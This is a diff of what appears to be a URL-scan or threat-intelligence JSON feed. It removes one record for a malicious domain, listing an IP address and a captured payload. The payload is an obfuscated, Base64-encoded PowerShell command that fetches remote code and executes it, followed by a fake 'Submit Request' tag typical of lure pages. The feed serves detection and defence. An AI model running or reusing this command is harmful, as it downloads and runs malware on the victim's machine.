@@ -2168,18 +2168,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxo6me6p15si0oml1g7ho1dx",
     "ScannedAt": "2026-12-15T04:08:57.724000+00:00"
-  },
-  {
-    "UrlDomain": "theaffluentempire.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "160.153.0.76"
-    ],
-    "Related": [],
-    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxo5byjt15pe0omln1hv5gd8",
-    "ScannedAt": "2026-12-15T03:32:51.315000+00:00"
   }
 ]
